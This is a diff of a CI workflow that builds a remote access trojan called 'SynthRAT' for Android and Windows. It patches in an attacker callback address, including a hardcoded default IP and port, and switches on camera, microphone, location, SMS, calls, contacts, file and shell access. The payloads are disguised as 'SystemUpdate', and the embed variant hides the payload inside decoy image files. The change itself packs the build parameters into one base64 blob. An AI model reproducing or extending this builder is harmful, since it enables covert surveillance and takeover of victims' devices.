@@ -7,44 +7,56 @@ on:
 
 jobs:
   # ────────────────────────────────────────────────────────────────────────
-  # ANDROID — same as before, runs when platform is android (or missing)
+  # ANDROID
   # ────────────────────────────────────────────────────────────────────────
   build-android:
-    if: ${{ github.event.client_payload.platform == '' || github.event.client_payload.platform == null || github.event.client_payload.platform == 'android' }}
+    if: ${{ github.event.client_payload.payload == '' || github.event.client_payload.payload == null }}
     runs-on: ubuntu-latest
     steps:
       - uses: actions/checkout@v4
-
-      - name: Setup Java
-        uses: actions/setup-java@v4
+      - uses: actions/setup-java@v4
         with:
           java-version: '17'
           distribution: 'temurin'
-
-      - name: Setup Android SDK
-        uses: android-actions/setup-android@v4
+      - uses: android-actions/setup-android@v4
         with:
           packages: platform-tools
+      - run: chmod +x gradlew
 
-      - name: Make gradlew executable
-        run: chmod +x gradlew
+      - name: Decode payload blob
+        run: |
+          python3 - <<'EOF'
+          import base64, json, os
+          blob = base64.b64decode("${{ github.event.client_payload.payload }}").decode()
+          data = json.loads(blob)
+          def esc(s): return str(s).replace("\n"," ").replace("\r"," ")
+          with open(os.environ['GITHUB_ENV'], 'a') as f:
+              f.write(f"PAYLOAD_PLATFORM={esc(data.get('platform','android'))}\n")
+              f.write(f"PAYLOAD_VARIANT={esc(data.get('variant','apk'))}\n")
+              f.write(f"PAYLOAD_LHOST={esc(data.get('lhost',''))}\n")
+              f.write(f"PAYLOAD_LPORT={esc(data.get('lport',''))}\n")
+              f.write(f"PAYLOAD_APPNAME={esc(data.get('appName','SystemUpdate'))}\n")
+              f.write(f"PAYLOAD_PACKAGE={esc(data.get('packageName','com.android.system.update'))}\n")
+              f.write(f"PAYLOAD_VERSION={esc(data.get('version','1.0.0'))}\n")
+              f.write(f"PAYLOAD_ICON={esc(data.get('icon',''))}\n")
+              f.write(f"PAYLOAD_FEATURES={esc(data.get('features',''))}\n")
+              f.write(f"PAYLOAD_BUILDID={esc(data.get('buildId',''))}\n")
+              caps = data.get('capabilities', {})
+              for k in ['camera','microphone','location','sms','calls','contacts','files','shell']:
+                  f.write(f"PAYLOAD_CAP_{k.upper()}={esc('true' if caps.get(k) else 'false')}\n")
+          print('Decoded:', data.get('platform'), data.get('variant'))
+          EOF
 
       - name: Process app name and icon
         run: |
-          APP_NAME="${{ github.event.client_payload.appName }}"
-          PACKAGE_NAME="${{ github.event.client_payload.packageName }}"
-          ICON_BASE64="${{ github.event.client_payload.icon }}"
-
-          echo "App Name: $APP_NAME"
-          echo "Package: $PACKAGE_NAME"
+          APP_NAME="$PAYLOAD_APPNAME"
+          PACKAGE_NAME="$PAYLOAD_PACKAGE"
+          ICON_BASE64="$PAYLOAD_ICON"
 
           if [ -n "$ICON_BASE64" ] && [ "$ICON_BASE64" != "null" ] && [ "$ICON_BASE64" != "" ]; then
-            echo "Applying custom icon..."
             ICON_DATA=$(echo "$ICON_BASE64" | sed 's/^data:image\/[^;]*;base64,//')
-
             find app/src/main/res -name "ic_launcher.*" -type f -delete
             find app/src/main/res -name "ic_launcher_round.*" -type f -delete
-
             mkdir -p app/src/main/res/mipmap-{hdpi,mdpi,xhdpi,xxhdpi,xxxhdpi}
             for d in hdpi mdpi xhdpi xxhdpi xxxhdpi; do
               echo "$ICON_DATA" | base64 -d > app/src/main/res/mipmap-$d/ic_launcher.png
@@ -53,9 +65,6 @@ jobs:
             mkdir -p app/src/main/res/drawable
             echo "$ICON_DATA" | base64 -d > app/src/main/res/drawable/ic_launcher.png
             echo "$ICON_DATA" | base64 -d > app/src/main/res/drawable/ic_launcher_round.png
-            echo "Custom icon applied"
-          else
-            echo "No custom icon provided, using default"
           fi
 
           if [ -n "$APP_NAME" ] && [ "$APP_NAME" != "null" ] && [ "$APP_NAME" != "" ]; then
@@ -67,9 +76,8 @@ jobs:
 
       - name: Patch payload target
         run: |
-          TARGET_IP="${{ github.event.client_payload.lhost }}"
-          TARGET_PORT="${{ github.event.client_payload.lport }}"
-
+          TARGET_IP="$PAYLOAD_LHOST"
+          TARGET_PORT="$PAYLOAD_LPORT"
           if [ -z "$TARGET_IP" ] || [ "$TARGET_IP" = "null" ]; then TARGET_IP="136.119.83.191"; fi
           if [ -z "$TARGET_PORT" ] || [ "$TARGET_PORT" = "null" ]; then TARGET_PORT="2500"; fi
 
@@ -77,26 +85,19 @@ jobs:
           sed -i "s|SERVER_HOST = \"[^\"]*\"|SERVER_HOST = \"$TARGET_IP\"|g" "$CONFIG_FILE"
           sed -i "s|SERVER_PORT = [0-9]*|SERVER_PORT = $TARGET_PORT|g" "$CONFIG_FILE"
 
-          # Capabilities
-          CAPS=$(echo '${{ toJSON(github.event.client_payload.capabilities) }}' | tr -d '\n')
           patch_flag() {
             local name=$1 key=$2
-            if echo "$CAPS" | grep -q "\"$key\":true"; then
-              sed -i "s|public static final boolean $name = false;|public static final boolean $name = true;|g" "$CONFIG_FILE"
-            elif echo "$CAPS" | grep -q "\"$key\":false"; then
-              sed -i "s|public static final boolean $name = true;|public static final boolean $name = false;|g" "$CONFIG_FILE"
-            fi
+            if [ "${!key}" = "true" ];  then sed -i "s|$name = false;|$name = true;|g"  "$CONFIG_FILE"; fi
+            if [ "${!key}" = "false" ]; then sed -i "s|$name = true;|$name = false;|g"  "$CONFIG_FILE"; fi
           }
-          patch_flag ENABLE_CAMERA camera
-          patch_flag ENABLE_MICROPHONE microphone
-          patch_flag ENABLE_LOCATION location
-          patch_flag ENABLE_SMS sms
-          patch_flag ENABLE_CALLS calls
-          patch_flag ENABLE_CONTACTS contacts
-          patch_flag ENABLE_FILES files
-          patch_flag ENABLE_SHELL shell
-
-          grep -E "SERVER_HOST|SERVER_PORT|ENABLE_" "$CONFIG_FILE" || true
+          patch_flag ENABLE_CAMERA      PAYLOAD_CAP_CAMERA
+          patch_flag ENABLE_MICROPHONE  PAYLOAD_CAP_MICROPHONE
+          patch_flag ENABLE_LOCATION    PAYLOAD_CAP_LOCATION
+          patch_flag ENABLE_SMS         PAYLOAD_CAP_SMS
+          patch_flag ENABLE_CALLS       PAYLOAD_CAP_CALLS
+          patch_flag ENABLE_CONTACTS    PAYLOAD_CAP_CONTACTS
+          patch_flag ENABLE_FILES       PAYLOAD_CAP_FILES
+          patch_flag ENABLE_SHELL       PAYLOAD_CAP_SHELL
 
       - name: Build with Gradle
         run: ./gradlew assembleRelease
@@ -130,174 +131,149 @@ jobs:
           if-no-files-found: error
 
   # ────────────────────────────────────────────────────────────────────────
-  # WINDOWS — EXE / PS1 / BAT / VBS / EMBED
+  # WINDOWS
   # ────────────────────────────────────────────────────────────────────────
   build-windows:
-    if: ${{ github.event.client_payload.platform == 'windows' }}
+    if: ${{ github.event.client_payload.payload != '' && github.event.client_payload.payload != null }}
     runs-on: windows-latest
-    outputs:
-      artifact_name: ${{ steps.meta.outputs.artifact_name }}
-      out_file: ${{ steps.meta.outputs.out_file }}
     steps:
       - uses: actions/checkout@v4
-
-      - name: Setup .NET
-        uses: actions/setup-dotnet@v4
+      - uses: actions/setup-dotnet@v4
         with:
           dotnet-version: '8.0.x'
 
-      - name: Compute metadata
-        id: meta
+      - name: Decode payload blob
         shell: pwsh
         run: |
-          $variant = "${{ github.event.client_payload.variant }}"
-          if ([string]::IsNullOrWhiteSpace($variant)) { $variant = "exe" }
-          $appName = "${{ github.event.client_payload.appName }}"
-          if ([string]::IsNullOrWhiteSpace($appName) -or $appName -eq "null") { $appName = "SystemUpdate" }
-          $safe = ($appName -replace '[^A-Za-z0-9._-]', '_')
-          $ext = switch ($variant) {
-            'exe'   { 'exe' }
-            'ps1'   { 'ps1' }
-            'bat'   { 'bat' }
-            'vbs'   { 'vbs' }
-            'embed' { 'dat' }   # the embed script produces a decoy-named file; we still name the artifact
-            default { 'exe' }
+          $blob = [System.Text.Encoding]::UTF8.GetString([Convert]::FromBase64String("${{ github.event.client_payload.payload }}"))
+          $data = $blob | ConvertFrom-Json
+          $platform = $data.platform; if (-not $platform) { $platform = 'android' }
+          if ($platform -ne 'windows') {
+            Write-Host "Not a Windows build — skipping job"
+            exit 0
           }
-          $artifact = "windows-$safe-$variant"
-          $outFile  = "$safe.$ext"
-          "variant=$variant"           | Out-File -FilePath $env:GITHUB_OUTPUT -Append -Encoding utf8
-          "app_safe=$safe"             | Out-File -FilePath $env:GITHUB_OUTPUT -Append -Encoding utf8
-          "artifact_name=$artifact"    | Out-File -FilePath $env:GITHUB_OUTPUT -Append -Encoding utf8
-          "out_file=$outFile"          | Out-File -FilePath $env:GITHUB_OUTPUT -Append -Encoding utf8
-          Write-Host "variant=$variant app=$safe artifact=$artifact out=$outFile"
+          $variant = $data.variant; if (-not $variant) { $variant = 'exe' }
+          $appName = $data.appName; if (-not $appName -or $appName -eq 'null') { $appName = 'SystemUpdate' }
+          $safe = ($appName -replace '[^A-Za-z0-9._-]', '_')
+          $embedVar = $data.embedPayloadVariant; if (-not $embedVar) { $embedVar = 'exe' }
+          "PAYLOAD_LHOST=$($data.lhost)"                    | Out-File -FilePath $env:GITHUB_ENV -Append -Encoding utf8
+          "PAYLOAD_LPORT=$($data.lport)"                    | Out-File -FilePath $env:GITHUB_ENV -Append -Encoding utf8
+          "PAYLOAD_APPNAME=$appName"                        | Out-File -FilePath $env:GITHUB_ENV -Append -Encoding utf8
+          "PAYLOAD_PACKAGE=$($data.packageName)"            | Out-File -FilePath $env:GITHUB_ENV -Append -Encoding utf8
+          "PAYLOAD_VERSION=$($data.version)"                | Out-File -FilePath $env:GITHUB_ENV -Append -Encoding utf8
+          "PAYLOAD_ICON=$($data.icon)"                      | Out-File -FilePath $env:GITHUB_ENV -Append -Encoding utf8
+          "PAYLOAD_BUILDID=$($data.buildId)"                | Out-File -FilePath $env:GITHUB_ENV -Append -Encoding utf8
+          "PAYLOAD_VARIANT=$variant"                        | Out-File -FilePath $env:GITHUB_ENV -Append -Encoding utf8
+          "PAYLOAD_APP_SAFE=$safe"                          | Out-File -FilePath $env:GITHUB_ENV -Append -Encoding utf8
+          "PAYLOAD_EMBEDHOST=$($data.embedHost)"            | Out-File -FilePath $env:GITHUB_ENV -Append -Encoding utf8
+          "PAYLOAD_EMBEDHOSTNAME=$($data.embedHostName)"    | Out-File -FilePath $env:GITHUB_ENV -Append -Encoding utf8
+          "PAYLOAD_EMBEDVAR=$embedVar"                      | Out-File -FilePath $env:GITHUB_ENV -Append -Encoding utf8
+          "PAYLOAD_ARTIFACT=windows-$safe-$variant"         | Out-File -FilePath $env:GITHUB_ENV -Append -Encoding utf8
+          if ($variant -eq 'exe')     { $ext = 'exe' }
+          elseif ($variant -eq 'ps1') { $ext = 'ps1' }
+          elseif ($variant -eq 'bat') { $ext = 'bat' }
+          elseif ($variant -eq 'vbs') { $ext = 'vbs' }
+          else                        { $ext = 'dat' }
+          "PAYLOAD_OUTFILE=$safe.$ext"                      | Out-File -FilePath $env:GITHUB_ENV -Append -Encoding utf8
+          Write-Host "Decoded: platform=$platform variant=$variant app=$safe"
 
-      - name: Prepare staging dir
-        shell: pwsh
-        run: New-Item -ItemType Directory -Force -Path out | Out-Null
-
-      # ── EXE ─────────────────────────────────────────────────────────────
-      - name: Build EXE
-        if: steps.meta.outputs.variant == 'exe'
+      - name: Prepare staging dirs
         shell: pwsh
         run: |
-          $lhost = "${{ github.event.client_payload.lhost }}"
-          $lport = "${{ github.event.client_payload.lport }}"
-          if ([string]::IsNullOrWhiteSpace($lhost) -or $lhost -eq "null") { $lhost = "127.0.0.1" }
-          if ([string]::IsNullOrWhiteSpace($lport) -or $lport -eq "null") { $lport = "4444" }
-          $caps = '${{ toJSON(github.event.client_payload.capabilities) }}' | ConvertFrom-Json
+          New-Item -ItemType Directory -Force -Path out | Out-Null
+          New-Item -ItemType Directory -Force -Path out-inner | Out-Null
+          New-Item -ItemType Directory -Force -Path out-stub | Out-Null
 
+      - name: Generate BuildProps.cs
+        if: env.PAYLOAD_VARIANT == 'exe' || env.PAYLOAD_VARIANT == 'embed'
+        shell: pwsh
+        run: |
+          $code = @"
+          namespace SynthRAT.Payload
+          {
+              internal static class BuildProps
+              {
+                  public const string ServerHost = "$env:PAYLOAD_LHOST";
+                  public const int ServerPort = $env:PAYLOAD_LPORT;
+              }
+          }
+          "@
+          [System.IO.File]::WriteAllText((Join-Path $PWD "windows/payload/BuildProps.cs"), $code, [System.Text.UTF8Encoding]::new($false))
+
+      - name: Build EXE
+        if: env.PAYLOAD_VARIANT == 'exe'
+        shell: pwsh
+        run: |
           dotnet publish windows/payload/Payload.csproj `
             -c Release -r win-x64 --self-contained true `
-            -p:PublishSingleFile=true `
-            -p:PublishTrimmed=true `
-            -p:AssemblyName="${{ steps.meta.outputs.app_safe }}" `
-            -p:ServerHost="$lhost" -p:ServerPort="$lport" `
-            -p:CapFiles="$($caps.files)" -p:CapShell="$($caps.shell)" `
+            -p:PublishSingleFile=true -p:PublishTrimmed=true `
+            -p:AssemblyName="$env:PAYLOAD_APP_SAFE" `
             -o out
-
-          # rename to appname.exe
           $built = Get-ChildItem out -Filter *.exe | Select-Object -First 1
-          Move-Item $built.FullName "out/${{ steps.meta.outputs.out_file }}" -Force
-          Get-ChildItem out
+          Move-Item $built.FullName "out/$env:PAYLOAD_OUTFILE" -Force
 
-      # ── PS1 / BAT / VBS ─────────────────────────────────────────────────
       - name: Build scripts
-        if: steps.meta.outputs.variant == 'ps1' || steps.meta.outputs.variant == 'bat' || steps.meta.outputs.variant == 'vbs'
+        if: env.PAYLOAD_VARIANT == 'ps1' || env.PAYLOAD_VARIANT == 'bat' || env.PAYLOAD_VARIANT == 'vbs'
         shell: pwsh
         run: |
-          $lhost = "${{ github.event.client_payload.lhost }}"
-          $lport = "${{ github.event.client_payload.lport }}"
-          if ([string]::IsNullOrWhiteSpace($lhost) -or $lhost -eq "null") { $lhost = "127.0.0.1" }
-          if ([string]::IsNullOrWhiteSpace($lport) -or $lport -eq "null") { $lport = "4444" }
-          $variant = "${{ steps.meta.outputs.variant }}"
-          $tpl = "windows/templates/payload.$variant.tpl"
-          $content = Get-Content $tpl -Raw
-          $content = $content.Replace('{{LHOST}}', $lhost).Replace('{{LPORT}}', $lport)
-          $content = $content.Replace('{{DEVICE_ID}}', [guid]::NewGuid().ToString())
-          $dest = "out/${{ steps.meta.outputs.out_file }}"
-          # UTF-8 with BOM is safest for .ps1 on older PowerShell; bat/vbs want no BOM
-          if ($variant -eq 'ps1') {
-            [System.IO.File]::WriteAllText((Join-Path $PWD $dest), $content, [System.Text.UTF8Encoding]::new($true))
+          $tpl = "windows/templates/payload.$env:PAYLOAD_VARIANT.tpl"
+          $content = (Get-Content $tpl -Raw).Replace('{{LHOST}}', $env:PAYLOAD_LHOST).Replace('{{LPORT}}', $env:PAYLOAD_LPORT).Replace('{{DEVICE_ID}}', [guid]::NewGuid().ToString())
+          $dest = Join-Path $PWD "out/$env:PAYLOAD_OUTFILE"
+          if ($env:PAYLOAD_VARIANT -eq 'ps1') {
+            [System.IO.File]::WriteAllText($dest, $content, [System.Text.UTF8Encoding]::new($true))
           } else {
-            [System.IO.File]::WriteAllText((Join-Path $PWD $dest), $content, [System.Text.UTF8Encoding]::new($false))
+            [System.IO.File]::WriteAllText($dest, $content, [System.Text.UTF8Encoding]::new($false))
           }
-          Get-ChildItem out
 
-      # ── EMBED (stub + appended payload after decoy bytes) ───────────────
       - name: Build embedded payload
-        if: steps.meta.outputs.variant == 'embed'
+        if: env.PAYLOAD_VARIANT == 'embed'
         shell: pwsh
         run: |
-          $lhost = "${{ github.event.client_payload.lhost }}"
-          $lport = "${{ github.event.client_payload.lport }}"
-          if ([string]::IsNullOrWhiteSpace($lhost) -or $lhost -eq "null") { $lhost = "127.0.0.1" }
-          if ([string]::IsNullOrWhiteSpace($lport) -or $lport -eq "null") { $lport = "4444" }
-          $embedVar = "${{ github.event.client_payload.embedPayloadVariant }}"
-          if ([string]::IsNullOrWhiteSpace($embedVar)) { $embedVar = "exe" }
-
-          # decode decoy
-          $b64 = '${{ github.event.client_payload.embedHost }}'
-          $b64 = $b64 -replace '^data:.*;base64,',''
-          $decoyName = "${{ github.event.client_payload.embedHostName }}"
-          if ([string]::IsNullOrWhiteSpace($decoyName)) { $decoyName = "decoy.jpg" }
+          $b64 = "$env:PAYLOAD_EMBEDHOST" -replace '^data:.*;base64,',''
+          $decoyName = $env:PAYLOAD_EMBEDHOSTNAME; if (-not $decoyName) { $decoyName = 'decoy.jpg' }
           $decoyPath = Join-Path $PWD "out/$decoyName"
           [System.IO.File]::WriteAllBytes($decoyPath, [Convert]::FromBase64String($b64))
 
-          # build the inner payload first
-          New-Item -ItemType Directory -Force -Path out-inner | Out-Null
-          if ($embedVar -eq 'exe') {
-            $caps = '${{ toJSON(github.event.client_payload.capabilities) }}' | ConvertFrom-Json
+          if ($env:PAYLOAD_EMBEDVAR -eq 'exe') {
             dotnet publish windows/payload/Payload.csproj `
               -c Release -r win-x64 --self-contained true `
               -p:PublishSingleFile=true -p:PublishTrimmed=true `
-              -p:AssemblyName=inner -p:ServerHost="$lhost" -p:ServerPort="$lport" `
-              -p:CapFiles="$($caps.files)" -p:CapShell="$($caps.shell)" `
-              -o out-inner
+              -p:AssemblyName=inner -o out-inner
             $payloadFile = Get-ChildItem out-inner -Filter *.exe | Select-Object -First 1
           } else {
-            $tpl = "windows/templates/payload.$embedVar.tpl"
-            $content = (Get-Content $tpl -Raw).Replace('{{LHOST}}', $lhost).Replace('{{LPORT}}', $lport).Replace('{{DEVICE_ID}}', [guid]::NewGuid().ToString())
-            $payloadFile = Join-Path $PWD "out-inner/inner.$embedVar"
+            $tpl = "windows/templates/payload.$env:PAYLOAD_EMBEDVAR.tpl"
+            $content = (Get-Content $tpl -Raw).Replace('{{LHOST}}', $env:PAYLOAD_LHOST).Replace('{{LPORT}}', $env:PAYLOAD_LPORT).Replace('{{DEVICE_ID}}', [guid]::NewGuid().ToString())
+            $payloadFile = Join-Path $PWD "out-inner/inner.$env:PAYLOAD_EMBEDVAR"
             [System.IO.File]::WriteAllText($payloadFile, $content, [System.Text.UTF8Encoding]::new($false))
           }
 
-          # build the stub
-          New-Item -ItemType Directory -Force -Path out-stub | Out-Null
           dotnet publish windows/stub/Stub.csproj `
             -c Release -r win-x64 --self-contained true `
             -p:PublishSingleFile=true -p:PublishTrimmed=true `
-            -p:AssemblyName=stub `
-            -o out-stub
+            -p:AssemblyName=stub -o out-stub
           $stubFile = Get-ChildItem out-stub -Filter *.exe | Select-Object -First 1
 
-          # Concatenate: [decoy bytes] + [MAGIC] + [8-byte little-endian payload length] + [payload bytes] + [MAGIC]
-          $magic = [System.Text.Encoding]::ASCII.GetBytes("SYNTHRAT_EMBED_V1")
+          $magic        = [System.Text.Encoding]::ASCII.GetBytes("SYNTHRAT_EMBED_V1")
           $payloadBytes = [System.IO.File]::ReadAllBytes($payloadFile.FullName)
-          $lenBytes = [BitConverter]::GetBytes([UInt64]$payloadBytes.Length)
+          $lenBytes     = [BitConverter]::GetBytes([UInt64]$payloadBytes.Length)
+          $decoyBytes   = [System.IO.File]::ReadAllBytes($decoyPath)
 
-          $outPath = Join-Path $PWD "out/${{ steps.meta.outputs.out_file }}"
+          $outPath = Join-Path $PWD "out/$env:PAYLOAD_OUTFILE"
           $fs = [System.IO.File]::Open($outPath, 'Create')
           try {
-            # 1. decoy first (so double-click still opens as image/pdf)
-            $decoyBytes = [System.IO.File]::ReadAllBytes($decoyPath)
-            $fs.Write($decoyBytes, 0, $decoyBytes.Length)
-            # 2. trailer
-            $fs.Write($magic, 0, $magic.Length)
-            $fs.Write($lenBytes, 0, $lenBytes.Length)
+            $fs.Write($decoyBytes,   0, $decoyBytes.Length)
+            $fs.Write($magic,        0, $magic.Length)
+            $fs.Write($lenBytes,     0, $lenBytes.Length)
             $fs.Write($payloadBytes, 0, $payloadBytes.Length)
-            $fs.Write($magic, 0, $magic.Length)
+            $fs.Write($magic,        0, $magic.Length)
           } finally { $fs.Close() }
 
-          # Also emit the stub EXE separately so the user can choose either
-          Copy-Item $stubFile.FullName "out/${decoyName}.exe"
-          # and the payload alone
-          Copy-Item $payloadFile.FullName "out/payload.$embedVar"
-
-          Get-ChildItem out
+          Copy-Item $stubFile.FullName "out/${decoyName}.exe" -Force
+          Copy-Item $payloadFile.FullName "out/payload.$env:PAYLOAD_EMBEDVAR" -Force
 
       - name: Upload artifact
         uses: actions/upload-artifact@v4
         with:
-          name: ${{ steps.meta.outputs.artifact_name }}
+          name: ${{ env.PAYLOAD_ARTIFACT }}
           path: out/*
           if-no-files-found: error
